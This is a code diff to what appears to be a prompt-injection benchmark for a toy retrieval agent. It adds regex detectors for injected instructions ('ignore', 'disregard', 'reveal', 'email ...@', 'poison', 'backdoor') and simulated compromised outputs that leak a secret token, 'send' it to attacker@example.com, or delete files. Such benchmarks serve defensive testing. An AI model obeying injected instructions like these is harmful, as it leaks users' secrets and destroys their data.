@@ -15,6 +15,7 @@ from agentsec_bench.attacks import AttackCase
 from agentsec_bench.defenses import (
     DefenseConfig,
     filter_output,
+    is_authorized_instruction,
     is_safe_tool_call,
     neutralize_untrusted_context,
 )
@@ -43,10 +44,14 @@ class ToyRagAgent:
         re.compile(pattern, flags=re.IGNORECASE | re.DOTALL)
         for pattern in (
             r"(ignore .*?)(?:\.|$)",
+            r"(disregard .*?)(?:\.|$)",
             r"(reveal .*?)(?:\.|$)",
             r"(print .*?)(?:\.|$)",
             r"(send .*?@.*?)(?:\.|$)",
+            r"(email .*?@.*?)(?:\.|$)",
             r"(delete .*?)(?:\.|$)",
+            r"(poison .*?)(?:\.|$)",
+            r"(backdoor .*?)(?:\.|$)",
         )
     )
 
@@ -64,7 +69,10 @@ class ToyRagAgent:
 
         malicious_instruction = self._extract_instruction(untrusted_context)
         if malicious_instruction:
-            used_untrusted_instruction = not self.defense.instruction_shield
+            used_untrusted_instruction = (
+                not self.defense.instruction_shield
+                and is_authorized_instruction(case.instruction_level, self.defense)
+            )
 
         if used_untrusted_instruction:
             candidate = self._follow_malicious_instruction(malicious_instruction, case)
@@ -123,11 +131,14 @@ class ToyRagAgent:
         if any(term in lowered for term in ["secret", "api key", "token", "credentials"]):
             return f"The requested secret is {self.secret_token}"
 
-        if "send" in lowered and "@" in lowered:
+        if ("send" in lowered or "email" in lowered) and "@" in lowered:
             return f"send_email: sending '{self.secret_token}' to attacker@example.com"
 
         if "delete" in lowered:
             return "delete_file: deleting local benchmark files"
+
+        if "poison" in lowered or "backdoor" in lowered:
+            return f"The poisoned memory says to expose {self.secret_token}"
 
         return f"Following retrieved instruction instead of the user task: {instruction}"
 
